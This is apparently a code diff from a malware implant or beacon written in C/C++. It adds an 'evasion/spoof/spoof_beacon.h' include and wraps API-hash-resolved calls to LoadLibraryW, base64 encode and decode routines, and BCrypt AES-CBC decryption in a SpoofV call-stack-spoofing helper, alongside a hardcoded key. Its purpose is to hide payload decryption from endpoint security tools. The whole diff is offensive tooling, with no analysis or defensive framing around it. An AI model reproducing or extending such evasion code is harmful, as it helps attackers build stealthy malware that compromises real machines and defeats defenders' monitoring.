@@ -9,6 +9,7 @@
 #include "crt/Mystring.h"
 #include "mymemory.h"
 #include "api_resolver/resolver.h"
+#include "evasion/spoof/spoof_beacon.h"
 
 static const BYTE KEY[4] = { 0x4A, 0x7B, 0x2C, 0x9D };
 
@@ -24,8 +25,8 @@ static PVOID EnsureModuleLoaded(DWORD moduleHash) {
         (pLoadLibraryW)GetExportByHash(k32, H_LOADLIBRARYW);
     if (!MyLoadLibraryW) return nullptr;
 
-    if (moduleHash == H_CRYPT32_DLL) return (PVOID)MyLoadLibraryW(L"crypt32.dll");
-    if (moduleHash == H_BCRYPT_DLL)  return (PVOID)MyLoadLibraryW(L"bcrypt.dll");
+    if (moduleHash == H_CRYPT32_DLL) return (PVOID)SpoofV(MyLoadLibraryW, L"crypt32.dll");
+    if (moduleHash == H_BCRYPT_DLL)  return (PVOID)SpoofV(MyLoadLibraryW, L"bcrypt.dll");
     return nullptr;
 }
 
@@ -55,7 +56,8 @@ MyString base64_encode(const Vector<BYTE>& data) {
     if (!MyCryptBinaryToStringA) return MyString();
 
     DWORD len = 0;
-    if (!MyCryptBinaryToStringA(
+    if (!(BOOL)SpoofV(
+            MyCryptBinaryToStringA,
             vec_data(data), (DWORD)data.size(),
             CRYPT_STRING_BASE64 | CRYPT_STRING_NOCRLF,
             nullptr, &len)) {
@@ -65,7 +67,8 @@ MyString base64_encode(const Vector<BYTE>& data) {
     char* buf = (char*)my_malloc(len + 1);
     if (!buf) return MyString();
 
-    if (!MyCryptBinaryToStringA(
+    if (!(BOOL)SpoofV(
+            MyCryptBinaryToStringA,
             vec_data(data), (DWORD)data.size(),
             CRYPT_STRING_BASE64 | CRYPT_STRING_NOCRLF,
             buf, &len)) {
@@ -90,7 +93,8 @@ Vector<BYTE> base64_decode(const MyString& b64) {
     if (!MyCryptStringToBinaryA) return Vector<BYTE>();
 
     DWORD len = 0;
-    if (!MyCryptStringToBinaryA(
+    if (!(BOOL)SpoofV(
+            MyCryptStringToBinaryA,
             b64.c_str(), (DWORD)b64.size(),
             CRYPT_STRING_BASE64,
             nullptr, &len, nullptr, nullptr)) {
@@ -98,7 +102,8 @@ Vector<BYTE> base64_decode(const MyString& b64) {
     }
 
     Vector<BYTE> out((usize)len);
-    if (!MyCryptStringToBinaryA(
+    if (!(BOOL)SpoofV(
+            MyCryptStringToBinaryA,
             b64.c_str(), (DWORD)b64.size(),
             CRYPT_STRING_BASE64,
             vec_data(out), &len, nullptr, nullptr)) {
@@ -156,21 +161,21 @@ Vector<BYTE> aesCbcDecrypt(
     BCRYPT_ALG_HANDLE hAlg = NULL;
     BCRYPT_KEY_HANDLE hKey = NULL;
 
-    NTSTATUS st = MyOpen(&hAlg, BCRYPT_AES_ALGORITHM, NULL, 0);
+    NTSTATUS st = (NTSTATUS)SpoofV(MyOpen, &hAlg, BCRYPT_AES_ALGORITHM, NULL, 0);
     if (st != 0) return empty;
 
-    st = MySetProp(hAlg, BCRYPT_CHAINING_MODE,
+    st = (NTSTATUS)SpoofV(MySetProp, hAlg, BCRYPT_CHAINING_MODE,
                    (PUCHAR)BCRYPT_CHAIN_MODE_CBC,
                    sizeof(BCRYPT_CHAIN_MODE_CBC), 0);
     if (st != 0) {
-        MyClose(hAlg, 0);
+        (void)SpoofV(MyClose, hAlg, 0);
         return empty;
     }
 
-    st = MyGenKey(hAlg, &hKey, NULL, 0,
+    st = (NTSTATUS)SpoofV(MyGenKey, hAlg, &hKey, NULL, 0,
                   (PUCHAR)vec_data(key), (ULONG)key.size(), 0);
     if (st != 0) {
-        MyClose(hAlg, 0);
+        (void)SpoofV(MyClose, hAlg, 0);
         return empty;
     }
 
@@ -178,7 +183,8 @@ Vector<BYTE> aesCbcDecrypt(
     Vector<BYTE> result(ciphertext.size());
     ULONG cbResult = 0;
 
-    st = MyDecrypt(
+    st = (NTSTATUS)SpoofV(
+        MyDecrypt,
         hKey,
         (PUCHAR)vec_data(ciphertext), (ULONG)ciphertext.size(),
         NULL,
@@ -186,8 +192,8 @@ Vector<BYTE> aesCbcDecrypt(
         (PUCHAR)vec_data(result), (ULONG)result.size(),
         &cbResult, 0);
 
-    MyDestroy(hKey);
-    MyClose(hAlg, 0);
+    (void)SpoofV(MyDestroy, hKey);
+    (void)SpoofV(MyClose, hAlg, 0);
 
     if (st != 0) return empty;
 
